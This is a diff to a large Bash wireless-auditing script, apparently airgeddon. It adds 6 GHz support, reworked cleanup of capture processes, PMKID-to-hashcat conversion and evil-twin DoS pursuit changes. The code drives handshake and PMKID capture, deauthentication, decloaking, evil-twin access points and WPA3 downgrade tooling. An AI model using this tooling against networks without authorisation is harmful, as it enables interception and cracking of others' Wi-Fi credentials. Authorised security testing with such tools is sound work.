-		while kill -0 "${parent_pid}" 2> /dev/null; do
+		while (( SECONDS < stop_deadline )); do
 			#An exited child may remain a zombie until its supervisor reaps it.
-			local process_state
 			process_state=$(ps -p "${parent_pid}" -o stat= 2> /dev/null)
 			if [[ -z "${process_state}" ]] || [[ "${process_state}" = Z* ]]; then
-				break
+				return
 			fi
 			sleep 0.2
 		done
+		if [[ "$(ps -p "${parent_pid}" -o args= 2> /dev/null)" = "${process_cmd_line}" ]]; then
+			kill -KILL "${parent_pid}" &> /dev/null
+		fi
 		return
 	fi
 
@@ -13988,6 +15321,10 @@ function kill_et_windows() {
 
 	if [ "${dos_pursuit_mode}" -eq 1 ]; then
 		kill_dos_pursuit_mode_processes
+		readarray -t DOS_PURSUIT_ET_PROCESSES < <(cat < "${tmpdir}${et_processesfile}" 2> /dev/null)
+		for item in "${DOS_PURSUIT_ET_PROCESSES[@]}"; do
+			kill_pid_and_children_recursive "${item}"
+		done
 	fi
 
 	for item in "${et_processes[@]}"; do
@@ -14010,6 +15347,11 @@ function kill_dos_pursuit_mode_processes() {
 
 	debug_print
 
+	if [[ "${1}" = "include_ap" ]] && [[ -n "${dos_pursuit_mode_ap_pid}" ]]; then
+		kill_pid_and_children_recursive "${dos_pursuit_mode_ap_pid}"
+		dos_pursuit_mode_ap_pid=""
+	fi
+
 	for item in "${dos_pursuit_mode_pids[@]}"; do
 		kill_pid_and_children_recursive "${item}"
 	done
@@ -14021,15 +15363,47 @@ function kill_dos_pursuit_mode_processes() {
 	sleep 1
 }
 
-#Set current channel reading it from file
+#Update DoS pursuit mode hostapd channel and band settings
+function update_dos_pursuit_mode_hostapd_config() {
+
+	debug_print
+
+	local dos_pm_hostapd_file
+	local dos_pm_hw_mode
+
+	if [ -n "${enterprise_mode}" ]; then
+		dos_pm_hostapd_file="${tmpdir}${hostapd_wpe_file}"
+	elif [ -n "${et_mode}" ]; then
+		dos_pm_hostapd_file="${tmpdir}${hostapd_file}"
+	else
+		return 0
+	fi
+
+	if [ "${channel}" -gt 14 ]; then
+		dos_pm_hw_mode="a"
+	else
+		dos_pm_hw_mode="g"
+	fi
+
+	sed -ri "s:(channel)=([0-9]{1,3}):\1=${channel}:" "${dos_pm_hostapd_file}" 2> /dev/null
+	sed -ri "s:(hw_mode)=([ag]):\1=${dos_pm_hw_mode}:" "${dos_pm_hostapd_file}" 2> /dev/null
+}
+
+#Set current channel and band reading them from files
 function recover_current_channel() {
 
 	debug_print
 
 	local recovered_channel
+	local recovered_band
 	recovered_channel=$(cat "${tmpdir}${channelfile}" 2> /dev/null)
 	if [ -n "${recovered_channel}" ]; then
 		channel="${recovered_channel}"
+	fi
+
+	recovered_band=$(cat "${tmpdir}${bandfile}" 2> /dev/null)
+	if [ -n "${recovered_band}" ]; then
+		target_band_id="${recovered_band}"
 	fi
 }
 
@@ -14043,9 +15417,19 @@ function convert_cap_to_hashcat_format() {
 		echo "1" | timeout -s SIGTERM 3 aircrack-ng "${enteredpath}" -J "${tmpdir}${hashcat_tmp_simple_name_file}" -b "${bssid}" > /dev/null 2>&1
 		return 0
 	else
+		local use_hcx_conversion=0
 		if [ "${hcx_conversion_needed}" -eq 1 ]; then
+			use_hcx_conversion=1
+		elif validate_hashcat_pmkid_version; then
+			if [ "${pmkid_detected_for_offline_decryption}" -eq 1 ]; then
+				use_hcx_conversion=1
+			fi
+		fi
+
+		if [ "${use_hcx_conversion}" -eq 1 ]; then
 			if hash hcxpcapngtool 2> /dev/null; then
 				hcxpcapngtool -o "${tmpdir}${hashcat_tmp_file}" "${enteredpath}" > /dev/null 2>&1
+				hashcat_handshake_cracking_plugin="${hashcat_pmkid_cracking_plugin}"
 				return 0
 			else
 				echo
@@ -14390,18 +15774,14 @@ function capture_handshake_evil_twin() {
 
 	if [ "${AIRGEDDON_WINDOWS_HANDLING}" = "xterm" ]; then
 		processidattack=$!
-		if [ "${et_dos_attack}" = "Deauther" ]; then
-			sleep "${sleeptimeattack}" && kill_pid_and_children_recursive "${processidattack}" &> /dev/null
-		else
-			sleep "${sleeptimeattack}" && kill "${processidattack}" &> /dev/null
-		fi
-	else
-		if [ "${et_dos_attack}" = "Deauther" ]; then
-			sleep "${sleeptimeattack}" && kill_pid_and_children_recursive "${processidattack}" &> /dev/null
-		else
-			sleep "${sleeptimeattack}" && kill "${processidattack}" &> /dev/null
-		fi
-		kill_tmux_windows "Capturing Handshake" &> /dev/null
+	fi
+
+	local capture_cleanup_mode=""
+	if [ "${et_dos_attack}" = "Deauther" ]; then
+		capture_cleanup_mode="process_tree"
+	fi
+	if ! interruptible_capture_wait "${sleeptimeattack}" "${processidattack}" "Capturing Handshake" "${processidcapture}" "${capture_cleanup_mode}"; then
+		return 2
 	fi
 
 	handshake_capture_check
@@ -14457,13 +15837,8 @@ function decloak_prequisites() {
 		return 1
 	fi
 
-	if [ "${channel}" -gt 14 ]; then
-		if [ "${interfaces_band_info['main_wifi_interface','5Ghz_allowed']}" -eq 0 ]; then
-			echo
-			language_strings "${language}" 515 "red"
-			language_strings "${language}" 115 "read"
-			return 1
-		fi
+	if ! check_6ghz_thirdparty_tools_compatibility; then
+		return 1
 	fi
 
 	echo
@@ -14497,6 +15872,7 @@ function exec_decloak_by_dictionary() {
 	fi
 
 	rm -rf "${tmpdir}decloak.log" > /dev/null 2>&1
+	iw dev "${interface}" set channel "${channel}" > /dev/null 2>&1
 	recalculate_windows_sizes
 	manage_output "+j -bg \"#000000\" -fg \"#FFFF00\" -geometry ${g1_topright_window} -T \"decloak by dictionary\"" "${unbuffer}${mdk_command} ${interface} p -t ${bssid} -f ${DICTIONARY} | tee ${tmpdir}decloak.log ${colorize}" "decloak by dictionary" "active"
 	wait_for_process "${mdk_command} ${interface} p -t ${bssid} -f ${DICTIONARY}" "decloak by dictionary"
@@ -14535,11 +15911,12 @@ function capture_pmkid_handshake() {
 		return 1
 	fi
 
-	if [ "${channel}" -gt 14 ]; then
-		if [ "${interfaces_band_info['main_wifi_interface','5Ghz_allowed']}" -eq 0 ]; then
-			echo
-			language_strings "${language}" 515 "red"
-			language_strings "${language}" 115 "read"
+	if ! check_target_band_supported_by_interface "main_wifi_interface"; then
+		return 1
+	fi
+
+	if [ "${1}" = "handshake" ]; then
+		if ! check_6ghz_thirdparty_tools_compatibility; then
 			return 1
 		fi
 	fi
@@ -15264,9 +16641,9 @@ function launch_certificates_analysis() {
 
 	if [ "${AIRGEDDON_WINDOWS_HANDLING}" = "xterm" ]; then
 		processidattack=$!
-		sleep "${sleeptimeattack}" && kill "${processidattack}" &> /dev/null
-	else
-		sleep "${sleeptimeattack}" && kill "${processidattack}" && kill_tmux_windows "Certificates Analysis" &> /dev/null
+	fi
+	if ! interruptible_capture_wait "${sleeptimeattack}" "${processidattack}" "Certificates Analysis" "${processidenterpriseidentitiescertificatescapture}"; then
+		return
 	fi
 
 	enterprise_certificates_check
@@ -15307,9 +16684,9 @@ function launch_identities_capture() {
 
 	if [ "${AIRGEDDON_WINDOWS_HANDLING}" = "xterm" ]; then
 		processidattack=$!
-		sleep "${sleeptimeattack}" && kill "${processidattack}" &> /dev/null
-	else
-		sleep "${sleeptimeattack}" && kill "${processidattack}" && kill_tmux_windows "Capturing Identities" &> /dev/null
+	fi
+	if ! interruptible_capture_wait "${sleeptimeattack}" "${processidattack}" "Capturing Identities" "${processidenterpriseidentitiescertificatescapture}"; then
+		return
 	fi
 
 	enterprise_identities_check
@@ -15343,9 +16720,9 @@ function launch_decloak_capture() {
 
 	if [ "${AIRGEDDON_WINDOWS_HANDLING}" = "xterm" ]; then
 		processidattack=$!
-		sleep "${sleeptimeattack}" && kill "${processidattack}" &> /dev/null
-	else
-		sleep "${sleeptimeattack}" && kill "${processidattack}" && kill_tmux_windows "Decloaking" &> /dev/null
+	fi
+	if ! interruptible_capture_wait "${sleeptimeattack}" "${processidattack}" "Decloaking" "${processiddecloak}"; then
+		return
 	fi
 
 	decloak_check
@@ -15371,9 +16748,9 @@ function launch_handshake_capture() {
 
 	if [ "${AIRGEDDON_WINDOWS_HANDLING}" = "xterm" ]; then
 		processidattack=$!
-		sleep "${sleeptimeattack}" && kill "${processidattack}" &> /dev/null
-	else
-		sleep "${sleeptimeattack}" && kill "${processidattack}" && kill_tmux_windows "Capturing Handshake" &> /dev/null
+	fi
+	if ! interruptible_capture_wait "${sleeptimeattack}" "${processidattack}" "Capturing Handshake" "${processidcapture}"; then
+		return
 	fi
 
 	handshake_capture_check
@@ -15518,13 +16895,23 @@ function launch_pmkid_capture() {
 
 		tcpdump -i "${interface}" wlan addr3 "${bssid}" -ddd > "${tmpdir}pmkid.bpf"
 
-		if [ "${channel}" -gt 14 ]; then
+		if [ "${target_band_id}" = "${band_6ghz}" ]; then
+			hcxdumptool_band_modifier="c"
+			hcxdumptool_band_name="6Ghz"
+		elif [ "${target_band_id}" = "${band_5ghz}" ]; then
 			hcxdumptool_band_modifier="b"
+			hcxdumptool_band_name="5Ghz"
 		else
 			hcxdumptool_band_modifier="a"
+			hcxdumptool_band_name="2.4Ghz"
 		fi
 
-		hcxdumptool_parameters="-c ${channel}${hcxdumptool_band_modifier} --rds=1 --bpf=${tmpdir}pmkid.bpf -w ${tmpdir}pmkid.pcapng"
+		if compare_floats_greater_or_equal "${hcxdumptool_version}" "${minimum_hcxdumptool_frequencies_version}"; then
+			hcxdumptool_frequency="${channels_to_freq_correspondence["${hcxdumptool_band_name},${channel}"]}"
+			hcxdumptool_parameters="-f ${hcxdumptool_frequency} --rds=1 --bpf=${tmpdir}pmkid.bpf -w ${tmpdir}pmkid.pcapng"
+		else
+			hcxdumptool_parameters="-c ${channel}${hcxdumptool_band_modifier} --rds=1 --bpf=${tmpdir}pmkid.bpf -w ${tmpdir}pmkid.pcapng"
+		fi
 	elif compare_floats_greater_or_equal "${hcxdumptool_version}" "${minimum_hcxdumptool_filterap_version}"; then
 		rm -rf "${tmpdir}target.txt" > /dev/null 2>&1
 		echo "${bssid//:}" > "${tmpdir}target.txt"
@@ -15653,14 +17040,38 @@ function explore_for_targets_option() {
 	rm -rf "${tmpdir}clts.csv" > /dev/null 2>&1
 
 	if [ "${interfaces_band_info['main_wifi_interface','5Ghz_allowed']}" -eq 0 ]; then
-		airodump_band_modifier="bg"
+		scan_6ghz_enabled=0
+		airodump_band_modifier="--band bg"
+	elif [ "${interfaces_band_info['main_wifi_interface','6Ghz_allowed']}" -eq 1 ]; then
+		scan_6ghz_enabled=1
+		ask_yesno 815 "no"
+		if [ "${yesno}" = "y" ]; then
+			airodump_freqs=""
+			for ch in "${channels_24ghz_list[@]}"; do
+				airodump_freqs+="${channels_to_freq_correspondence["2.4Ghz,${ch}"]},"
+			done
+			for ch in "${channels_5ghz_list[@]}"; do
+				airodump_freqs+="${channels_to_freq_correspondence["5Ghz,${ch}"]},"
+			done
+			for ch in "${channels_6ghz_list[@]}"; do
+				airodump_freqs+="${channels_to_freq_correspondence["6Ghz,${ch}"]},"
+			done
+			airodump_freqs="${airodump_freqs%,}"
+			airodump_band_modifier="-C ${airodump_freqs}"
+		else
+			scan_6ghz_enabled=0
+			airodump_band_modifier="--band abg"
+		fi
 	else
-		airodump_band_modifier="abg"
+		scan_6ghz_enabled=0
+		airodump_band_modifier="--band abg"
 	fi
 
 	recalculate_windows_sizes
-	manage_output "+j -bg \"#000000\" -fg \"#FFFFFF\" -geometry ${g1_topright_window} -T \"Exploring for targets\"" "airodump-ng -w ${tmpdir}nws${cypher_cmd}${interface} --band ${airodump_band_modifier}" "Exploring for targets" "active"
-	wait_for_process "airodump-ng -w ${tmpdir}nws${cypher_cmd}${interface} --band ${airodump_band_modifier}" "Exploring for targets"
+	manage_output "+j -bg \"#000000\" -fg \"#FFFFFF\" -geometry ${g1_topright_window} -T \"Exploring for targets\"" "airodump-ng -w ${tmpdir}nws${cypher_cmd}${interface} ${airodump_band_modifier}" "Exploring for targets" "active"
+	if ! wait_for_process "airodump-ng -w ${tmpdir}nws${cypher_cmd}${interface} ${airodump_band_modifier}" "Exploring for targets"; then
+		return 1
+	fi
 	targetline=$(awk '/(^Station[s]?|^Client[es]?)/{print NR}' "${tmpdir}nws-01.csv" 2> /dev/null)
 	targetline=$((targetline - 1))
 	head -n "${targetline}" "${tmpdir}nws-01.csv" &> "${tmpdir}nws.csv"
@@ -15676,7 +17087,8 @@ function explore_for_targets_option() {
 
 	rm -rf "${tmpdir}nws.txt" > /dev/null 2>&1
 	rm -rf "${tmpdir}wnws.txt" > /dev/null 2>&1
-	local i=0
+	declare -gA target_bands=()
+	local target_index=0
 	local enterprise_network_counter
 	local pure_wpa3
 	while IFS=, read -r exp_mac _ _ exp_channel _ exp_enc _ exp_auth exp_power _ _ _ exp_idlength exp_essid; do
@@ -15698,10 +17110,18 @@ function explore_for_targets_option() {
 			exp_essid=${exp_essid%,*}
 			exp_essid=${exp_essid:1:${exp_idlength}}
 
-			if [[ ${exp_channel} =~ ${valid_channels_24_and_5_ghz_regexp} ]]; then
-				exp_channel=$(echo "${exp_channel}" | awk '{gsub(/ /,""); print}')
+			if [ "${interfaces_band_info['main_wifi_interface','6Ghz_allowed']}" -eq 1 ] && [ "${scan_6ghz_enabled}" != "0" ]; then
+				if [[ ${exp_channel} =~ ${valid_channels_24_5_and_6_ghz_regexp} ]]; then
+					exp_channel=$(echo "${exp_channel}" | awk '{gsub(/ /,""); print}')
+				else
+					exp_channel=0
+				fi
 			else
-				exp_channel=0
+				if [[ ${exp_channel} =~ ${valid_channels_24_and_5_ghz_regexp} ]]; then
+					exp_channel=$(echo "${exp_channel}" | awk '{gsub(/ /,""); print}')
+				else
+					exp_channel=0
+				fi
 			fi
 
 			if [[ "${exp_essid}" = "" ]] || [[ "${exp_channel}" = "-1" ]]; then
@@ -15758,7 +17178,7 @@ function explore_for_targets_option() {
 		return 1
 	fi
 
-	sort -t "," -d -k 3 "${tmpdir}nws.txt" > "${tmpdir}wnws.txt"
+	sort -t "," -n -k 3 "${tmpdir}nws.txt" > "${tmpdir}wnws.txt"
 	select_target "${select_secondary}"
 }
 
@@ -15780,6 +17200,12 @@ function explore_for_wps_targets_option() {
 
 	echo
 	language_strings "${language}" 66 "yellow"
+	if [ "${interfaces_band_info['main_wifi_interface','6Ghz_allowed']}" -eq 1 ]; then
+		echo
+		language_strings "${language}" 814 "yellow"
+		language_strings "${language}" 115 "read"
+	fi
+
 	echo
 	if ! grep -qe "${interface}" <(echo "${!wash_ifaces_already_set[@]}"); then
 		language_strings "${language}" 353 "blue"
@@ -15809,7 +17235,9 @@ function explore_for_wps_targets_option() {
 
 	recalculate_windows_sizes
 	manage_output "+j -bg \"#000000\" -fg \"#FFFFFF\" -geometry ${g1_topright_window} -T \"Exploring for WPS targets\"" "wash -i \"${interface}\"${wash_ifaces_already_set[${interface}]}${wash_band_modifier} | tee \"${tmpdir}wps.txt\"" "Exploring for WPS targets" "active"
-	wait_for_process "wash -i \"${interface}\"${wash_ifaces_already_set[${interface}]}${wash_band_modifier}" "Exploring for WPS targets"
+	if ! wait_for_process "wash -i \"${interface}\"${wash_ifaces_already_set[${interface}]}${wash_band_modifier}" "Exploring for WPS targets"; then
+		return 1
+	fi
 
 	readarray -t WASH_PREVIEW < <(cat < "${tmpdir}wps.txt" 2> /dev/null)
 
@@ -15840,35 +17268,41 @@ function explore_for_wps_targets_option() {
 		return 1
 	fi
 
+	local max_wps_count=0
+	local wps_index_width=1
+	max_wps_count=$((washlines - wash_start_data_line))
+	if [ "${max_wps_count}" -lt 1 ]; then
+		max_wps_count=1
+	fi
+	wps_index_width=${#max_wps_count}
+
 	clear
 	language_strings "${language}" 104 "title"
 	echo
-	language_strings "${language}" 349 "green"
+	local header_line
+	header_line=$(replace_string_vars "${language}" 349)
+	if [ "${wps_index_width}" -eq 1 ]; then
+		header_line="${header_line# }"
+	elif [ "${wps_index_width}" -ge 3 ]; then
+		header_line=" ${header_line}"
+	fi
+	echo_green "${header_line}"
 	print_large_separator
 
-	local i=0
+	local target_index=0
 	local wash_counter=0
+	local expwps_band
+	local band_width=8
+	local wpssp_band
 	declare -A wps_lockeds
 	wps_lockeds[${wash_counter}]="No"
 	while IFS=, read -r expwps_line; do
 
-		i=$((i + 1))
+		target_index=$((target_index + 1))
 
-		if [ "${i}" -le "${wash_start_data_line}" ]; then
+		if [ "${target_index}" -le "${wash_start_data_line}" ]; then
 			continue
 		else
-			wash_counter=$((wash_counter + 1))
-
-			if [[ "${wash_counter}" =~ ^[0-9]+$ ]]; then
-				if [ "${wash_counter}" -le 9 ]; then
-					wpssp1=" "
-				else
-					wpssp1=""
-				fi
-			else
-				wpssp1=""
-			fi
-
 			expwps_bssid=$(echo "${expwps_line}" | awk '{print $1}')
 			expwps_channel=$(echo "${expwps_line}" | awk '{print $2}')
 			expwps_power=$(echo "${expwps_line}" | awk '{print $3}')
@@ -15889,6 +17323,24 @@ function explore_for_wps_targets_option() {
 				fi
 			else
 				wpssp2=""
+			fi
+
+			expwps_band=""
+			if [[ "${expwps_channel}" =~ ^[0-9]+$ ]]; then
+				if [[ "${expwps_channel}" -ge 1 ]] && [[ "${expwps_channel}" -le 14 ]]; then
+					expwps_band="${band_24ghz}"
+				elif [[ "${expwps_channel}" -ge 15 ]]; then
+					expwps_band="${band_5ghz}"
+				fi
+			fi
+
+			wash_counter=$((wash_counter + 1))
+
+			wpssp1=$(printf "%*s" $((wps_index_width - ${#wash_counter})) "")
+			if [ -n "${expwps_band}" ]; then
+				wpssp_band=$(printf "%*s" $((band_width - ${#expwps_band})) "")
+			else
+				wpssp_band=$(printf "%*s" "${band_width}" "")
 			fi
 
 			if [[ "${expwps_power}" = "" ]] || [[ "${expwps_power}" = "-00" ]]; then
@@ -15925,7 +17377,7 @@ function explore_for_wps_targets_option() {
 			wps_channels["${wash_counter}"]=${expwps_channel}
 			wps_macs["${wash_counter}"]=${expwps_bssid}
 			wps_lockeds["${wash_counter}"]=${expwps_locked}
-			echo -e "${wash_color} ${wpssp1}${wash_counter})   ${expwps_bssid}  ${wpssp2}${expwps_channel}    ${wpssp4}${expwps_power}%   ${expwps_version}   ${expwps_locked}${wpssp3}   ${expwps_essid}"
+			echo -e "${wash_color} ${wpssp1}${wash_counter})   ${expwps_bssid}  ${wpssp2}${expwps_channel}   ${expwps_band}${wpssp_band}    ${wpssp4}${expwps_power}%   ${expwps_version}   ${expwps_locked}${wpssp3}   ${expwps_essid}"
 		fi
 	done < <(cat <(head -n 2 "${tmpdir}wps.txt") <(tail -n +3 "${tmpdir}wps.txt" | sort -k3,3n 2> /dev/null))
 
@@ -15933,6 +17385,10 @@ function explore_for_wps_targets_option() {
 	if [ "${wash_counter}" -eq 1 ]; then
 		language_strings "${language}" 70 "yellow"
 		selected_wps_target_network=1
+		if [ "${wps_lockeds[${selected_wps_target_network}]}" = "Yes" ]; then
+			echo
+			language_strings "${language}" 666 "yellow"
+		fi
 		language_strings "${language}" 115 "read"
 	else
 		print_large_separator
@@ -15940,7 +17396,7 @@ function explore_for_wps_targets_option() {
 		read -rp "> " selected_wps_target_network
 	fi
 
-	while [[ ! ${selected_wps_target_network} =~ ^[[:digit:]]+$ ]] || ((selected_wps_target_network < 1 || selected_wps_target_network > wash_counter)) || [[ ${wps_lockeds[${selected_wps_target_network}]} = "Yes" ]]; do
+	while [[ ! ${selected_wps_target_network} =~ ^[[:digit:]]+$ ]] || ((selected_wps_target_network < 1 || selected_wps_target_network > wash_counter)) || { [ "${wash_counter}" -gt 1 ] && [[ ${wps_lockeds[${selected_wps_target_network}]} = "Yes" ]]; }; do
 
 		if [[ ${selected_wps_target_network} =~ ^[[:digit:]]+$ ]] && ((selected_wps_target_network >= 1 && selected_wps_target_network <= wash_counter)); then
 			if [ "${wps_lockeds[${selected_wps_target_network}]}" = "Yes" ]; then
@@ -15966,6 +17422,7 @@ function explore_for_wps_targets_option() {
 	wps_essid=${wps_network_names[${selected_wps_target_network}]}
 	check_hidden_essid "wps" "verify"
 	wps_channel=${wps_channels[${selected_wps_target_network}]}
+	set_wps_target_band_id_from_channel
 	wps_bssid=${wps_macs[${selected_wps_target_network}]}
 	wps_locked=${wps_lockeds[${selected_wps_target_network}]}
 	enterprise_network_selected=0
@@ -15980,12 +17437,31 @@ function select_target() {
 	local select_secondary="${1}"
 	local secondary_target_network=""
 
+	local target_index=0
+	local total_networks=0
+	local index_width=1
+	local header_line=""
+	local exp_band
+	local pure_wpa3_target
+	local band_width=8
+	local sp_band
+	total_networks=$(wc -l < "${tmpdir}wnws.txt" 2> /dev/null)
+	if [[ -z "${total_networks}" ]] || [ "${total_networks}" -lt 1 ]; then
+		total_networks=1
+	fi
+	index_width=${#total_networks}
+	header_line=$(replace_string_vars "${language}" 69)
+	if [ "${index_width}" -eq 1 ]; then
+		header_line="${header_line# }"
+	elif [ "${index_width}" -ge 3 ]; then
+		header_line=" ${header_line}"
+	fi
+
 	clear
 	language_strings "${language}" 104 "title"
 	echo
-	language_strings "${language}" 69 "green"
+	echo_green "${header_line}"
 	print_large_separator
-	local i=0
 	while IFS=, read -r exp_mac exp_channel exp_power exp_essid; do
 
 		#Encryption and authentication are the final fields; the ESSID can contain commas.
@@ -15994,13 +17470,9 @@ function select_target() {
 		exp_enc=${exp_essid##*,}
 		exp_essid=${exp_essid%,*}
 
-		i=$((i + 1))
+		target_index=$((target_index + 1))
 
-		if [ "${i}" -le 9 ]; then
-			sp1=" "
-		else
-			sp1=""
-		fi
+		sp1=$(printf "%*s" $((index_width - ${#target_index})) "")
 
 		if [ "${exp_channel}" -le 9 ]; then
 			sp2="  "
@@ -16014,6 +17486,27 @@ function select_target() {
 			sp2=" "
 		else
 			sp2=""
+		fi
+
+		exp_band=""
+		pure_wpa3_target=""
+		[[ ${exp_auth} =~ ^[[:blank:]](SAE)$ ]] && pure_wpa3_target="${BASH_REMATCH[1]}"
+		if [ "${interfaces_band_info['main_wifi_interface','6Ghz_allowed']}" -eq 1 ] && [ "${scan_6ghz_enabled}" != "0" ] && [[ "${exp_channel}" =~ ^(1|5|9|13)$ ]] && [ "${pure_wpa3_target}" = "SAE" ]; then
+			exp_band="2.4/6${ghz}"
+		elif [ "${interfaces_band_info['main_wifi_interface','6Ghz_allowed']}" -eq 1 ] && [ "${scan_6ghz_enabled}" != "0" ] && contains_element "${exp_channel}" "${channels_5ghz_list[@]}" && contains_element "${exp_channel}" "${channels_6ghz_list[@]}" && [ "${pure_wpa3_target}" = "SAE" ]; then
+			exp_band="5/6${ghz}"
+		elif [[ "${exp_channel}" -ge 1 ]] && [[ "${exp_channel}" -le 14 ]]; then
+			exp_band="${band_24ghz}"
+		elif [ "${interfaces_band_info['main_wifi_interface','6Ghz_allowed']}" -eq 1 ] && [ "${scan_6ghz_enabled}" != "0" ] && [[ "${exp_channel}" =~ ^${valid_channels_6_ghz_regexp}$ ]] && [ "${pure_wpa3_target}" = "SAE" ]; then
+			exp_band="${band_6ghz}"
+		elif [[ "${exp_channel}" -ge 15 ]]; then
+			exp_band="${band_5ghz}"
+		fi
+		sp_band=""
+		if [ -n "${exp_band}" ]; then
+			sp_band=$(printf "%*s" $((band_width - ${#exp_band})) "")
+		else
+			sp_band=$(printf "%*s" "${band_width}" "")
 		fi
 
 		if [ "${exp_power}" = "" ]; then
@@ -16045,16 +17538,17 @@ function select_target() {
 			sp6=" "
 		fi
 
-		network_names["${i}"]=${exp_essid}
-		channels["${i}"]=${exp_channel}
-		macs["${i}"]=${exp_mac}
-		encs["${i}"]=${exp_enc}
-		types["${i}"]=${exp_auth}
-		echo -e "${airodump_color} ${sp1}${i})${client}  ${sp5}${exp_mac}  ${sp2}${exp_channel}    ${sp4}${exp_power}%   ${exp_enc}${sp6}   ${exp_essid}"
+		network_names["${target_index}"]=${exp_essid}
+		channels["${target_index}"]=${exp_channel}
+		macs["${target_index}"]=${exp_mac}
+		encs["${target_index}"]=${exp_enc}
+		types["${target_index}"]=${exp_auth}
+		target_bands["${target_index}"]=${exp_band}
+		echo -e "${airodump_color} ${sp1}${target_index})${client}  ${sp5}${exp_mac}  ${sp2}${exp_channel}   ${exp_band}${sp_band}    ${sp4}${exp_power}%   ${exp_enc}${sp6}   ${exp_essid}"
 	done < "${tmpdir}wnws.txt"
 
 	echo
-	if [ "${i}" -eq 1 ]; then
+	if [ "${target_index}" -eq 1 ]; then
 		language_strings "${language}" 70 "yellow"
 		selected_target_network=1
 		language_strings "${language}" 115 "read"
@@ -16065,7 +17559,7 @@ function select_target() {
 		read -rp "> " selected_target_network
 	fi
 
-	while [[ ! ${selected_target_network} =~ ^[[:digit:]]+$ ]] || ((selected_target_network < 1 || selected_target_network > i)); do
+	while [[ ! ${selected_target_network} =~ ^[[:digit:]]+$ ]] || ((selected_target_network < 1 || selected_target_network > target_index)); do
 		echo
 		language_strings "${language}" 72 "red"
 		echo
@@ -16076,12 +17570,14 @@ function select_target() {
 	essid=${network_names[${selected_target_network}]}
 	check_hidden_essid "normal" "verify"
 	channel=${channels[${selected_target_network}]}
+	set_target_band_id_from_channel
 	bssid=${macs[${selected_target_network}]}
 	enc=${encs[${selected_target_network}]}
 	secondary_bssid=""
 	secondary_essid=""
 	secondary_channel=""
 	secondary_enc=""
+	secondary_target_band_id=""
 
 	if [[ "${types[${selected_target_network}]}" =~ MGT ]] || [[ "${types[${selected_target_network}]}" =~ CMAC && ! "${types[${selected_target_network}]}" =~ PSK ]]; then
 		enterprise_network_selected=1
@@ -16095,20 +17591,20 @@ function select_target() {
 
 	if [ "${select_secondary}" = "secondary" ]; then
 		echo
-		ask_yesno 804 "yes"
-		if [ "${yesno}" = "y" ] && [ "${i}" -gt 1 ]; then
-			language_strings "${language}" 805 "green"
+		ask_yesno 857 "yes"
+		if [ "${yesno}" = "y" ] && [ "${target_index}" -gt 1 ]; then
+			language_strings "${language}" 858 "green"
 			read -rp "> " secondary_target_network
 
-			while [[ ! ${secondary_target_network} =~ ^[[:digit:]]+$ ]] || ((secondary_target_network < 1 || secondary_target_network > i)) || [[ "${secondary_target_network}" -eq "${selected_target_network}" ]]; do
+			while [[ ! ${secondary_target_network} =~ ^[[:digit:]]+$ ]] || ((secondary_target_network < 1 || secondary_target_network > target_index)) || [[ "${secondary_target_network}" -eq "${selected_target_network}" ]]; do
 				echo
 				if [[ ${secondary_target_network} =~ ^[[:digit:]]+$ ]] && [[ "${secondary_target_network}" -eq "${selected_target_network}" ]]; then
-					language_strings "${language}" 811 "red"
+				language_strings "${language}" 863 "red"
 				else
 					language_strings "${language}" 72 "red"
 				fi
 				echo
-				language_strings "${language}" 805 "green"
+				language_strings "${language}" 858 "green"
 				read -rp "> " secondary_target_network
 			done
 
@@ -16116,6 +17612,7 @@ function select_target() {
 			secondary_channel=${channels[${secondary_target_network}]}
 			secondary_bssid=${macs[${secondary_target_network}]}
 			secondary_enc=${encs[${secondary_target_network}]}
+			secondary_target_band_id=${target_bands[${secondary_target_network}]}
 		fi
 	fi
 }
@@ -16262,7 +17759,9 @@ function wpa3_downgrade_prerequisites() {
 	echo
 	language_strings "${language}" 325 "blue"
 
-	prepare_wpa3_downgrade_interface
+	if ! prepare_wpa3_downgrade_interface; then
+		return 1
+	fi
 	exec_wpa3_downgrade_attack
 }
 
@@ -16305,6 +17804,15 @@ function et_prerequisites() {
 				language_strings "${language}" 293 "title"
 			;;
 		esac
+	fi
+
+	if [[ -z "${enterprise_mode}" ]] && ! check_iptables_nftables_nat_support; then
+		echo
+		language_strings "${language}" 848 "red"
+		language_strings "${language}" 115 "read"
+		return_to_et_main_menu=1
+		return_to_et_main_menu_from_beef=1
+		return
 	fi
 
 	print_iface_selected
@@ -16389,6 +17897,9 @@ function et_prerequisites() {
 		language_strings "${language}" 26 "blue"
 
 		echo
+		language_strings "${language}" 834 "blue"
+
+		echo
 		language_strings "${language}" 31 "blue"
 	else
 		if ! ask_bssid; then
@@ -16408,8 +17919,15 @@ function et_prerequisites() {
 				return_to_et_main_menu=1
 			fi
 			return
+		elif ! check_target_band_supported_by_interface "main_wifi_interface"; then
+			if [ -n "${enterprise_mode}" ]; then
+				return_to_enterprise_main_menu=1
+			else
+				return_to_et_main_menu=1
+			fi
+			return
 		else
-			if [[ "${dos_pursuit_mode}" -eq 1 ]] && [[ -n "${channel}" ]] && [[ "${channel}" -gt 14 ]] && [[ "${interfaces_band_info['secondary_wifi_interface','5Ghz_allowed']}" -eq 0 ]]; then
+			if [[ "${dos_pursuit_mode}" -eq 1 && ( ("${target_band_id}" = "${band_6ghz}" && "${interfaces_band_info['secondary_wifi_interface','6Ghz_allowed']}" -eq 0) || ("${target_band_id}" = "${band_5ghz}" && "${interfaces_band_info['secondary_wifi_interface','5Ghz_allowed']}" -eq 0) ) ]]; then
 				echo
 				language_strings "${language}" 394 "red"
 				language_strings "${language}" 115 "read"
@@ -16507,10 +18025,15 @@ function et_prerequisites() {
 	echo
 	language_strings "${language}" 296 "yellow"
 	language_strings "${language}" 115 "read"
-	prepare_et_interface
+
+	if ! prepare_et_interface; then
+		return 1
+	fi
 
 	rm -rf "${tmpdir}${channelfile}" > /dev/null 2>&1
 	echo "${channel}" > "${tmpdir}${channelfile}"
+	rm -rf "${tmpdir}${bandfile}" > /dev/null 2>&1
+	echo "${target_band_id}" > "${tmpdir}${bandfile}"
 
 	if [ -n "${enterprise_mode}" ]; then
 		exec_enterprise_attack
@@ -16610,7 +18133,7 @@ function et_dos_menu() {
 	language_strings "${language}" 140 aireplay_attack_dependencies[@]
 	language_strings "${language}" 141 mdk_attack_dependencies[@]
 	if [ -z "${enterprise_mode}" ] && [ "${et_mode}" = "et_captive_portal" ]; then
-		language_strings "${language}" 803 deauther_attack_dependencies[@]
+		language_strings "${language}" 856 deauther_attack_dependencies[@]
 	fi
 	print_hint
 
